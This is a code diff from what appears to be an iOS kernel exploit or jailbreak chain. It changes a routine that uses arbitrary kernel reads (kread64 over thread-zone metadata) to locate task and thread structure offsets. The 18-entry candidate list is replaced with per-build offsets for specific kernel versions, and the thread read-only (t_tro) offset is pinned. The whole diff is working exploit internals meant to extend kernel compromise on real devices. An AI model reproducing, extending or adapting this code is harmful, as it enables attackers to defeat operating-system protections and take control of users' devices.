@@ -4926,13 +4926,20 @@ static uint32_t rc_learn_tro_tag(uint64_t canonTro)
     samples[0].hdr = samples[1].hdr = krw_thread_zone_hdr;
     samples[0].epp = samples[1].epp = krw_thread_zone_epp;
 
-    // Scan task struct for the threads queue_head over statically
-    // derived candidates: offTask in [0x40,0x400) x tt_next in a
-    // finite candidate set (legacy 0x418; xnu-main thread.h parses
-    // 0x380..0x3d0 by CONFIG variant; +808 machine_thread delta
-    // variants 0x6a8..0x6e0 for the 27.0 embedded-state layout).
-    // Alignment uses VA pageoff (== PA pageoff), no walk needed
-    // for filtering. Pure reads of the task page; no deref.
+    // Scan task struct for the threads queue_head over upstream
+    // Terminus-derived candidates (kolbicz Beta 5 core /
+    // Revealer-team Terminus rc_layout + offsets_24a94425.h):
+    //   tt_next = t_tro - 0x10 (queue_chain precedes t_tro)
+    //   24A446H18_5 (this device): t_tro 0x420 -> tt 0x410
+    //   24A446H18 (18,1/18,2/18,3): t_tro 0x428 -> tt 0x418
+    //   24B156A13:                  t_tro 0x408 -> tt 0x3f8
+    // The earlier xnu-main header-tally candidates (0x380..0x3d0,
+    // +808-shifted variants) were dropped: published xnu main is
+    // xnu-12377-era and xnu-13432 sources are unpublished, so
+    // those tallies never described this kernel (they also never
+    // contained the correct 0x410 here). Alignment uses VA
+    // pageoff (== PA pageoff), no walk needed for filtering.
+    // Pure reads of the task page; no deref.
     uint64_t selfTask = task_self();
     uint32_t chosenOff = 0;
     uint32_t chosenTT = off_thread_task_threads_next;
@@ -4946,14 +4953,12 @@ static uint32_t rc_learn_tro_tag(uint64_t canonTro)
     uint32_t hitIP[8] = {0, 0, 0, 0, 0, 0, 0, 0};
     int hitCnt = 0;
     if (selfTask && krw_thread_zone_elemsize && krw_thread_zone_epp) {
-        static const uint32_t ttCands[18] = {
-            0x418, 0x380, 0x388, 0x398, 0x3a0, 0x3b0, 0x3b8, 0x3c0,
-            0x3c8, 0x3d0, 0x6a8, 0x6b0, 0x6b8, 0x6c0, 0x6c8, 0x6d0,
-            0x6d8, 0x6e0 };
+        static const uint32_t ttCands[5] = {
+            0x410, 0x418, 0x408, 0x400, 0x3f8 };
         uint64_t vals[121];
         for (int i = 0; i < 121; i++)
             vals[i] = kread64(selfTask + 0x40 + i * 8);
-        for (int ti = 0; ti < 18; ti++) {
+        for (int ti = 0; ti < 5; ti++) {
             uint32_t tt = ttCands[ti];
             for (int oi = 0; oi < 120; oi++) {
                 uint32_t off = 0x40 + (uint32_t)oi * 8;
@@ -5002,8 +5007,11 @@ static uint32_t rc_learn_tro_tag(uint64_t canonTro)
             samples[0].epp = samples[1].epp = krw_thread_zone_epp;
         } else {
             // Pin runtime offsets (single source for all walks).
+            // t_tro immediately follows the queue_chain (tt_next),
+            // so pin it too (rc_layout derives it the same way).
             off_task_threads_next = chosenOff;
             off_thread_task_threads_next = chosenTT;
+            off_thread_t_tro = chosenTT + 0x10;
         }
     }
     printf("[td] d1b headOff=%x cands=%d tt=%x\n", chosenOff, headCands, chosenTT);
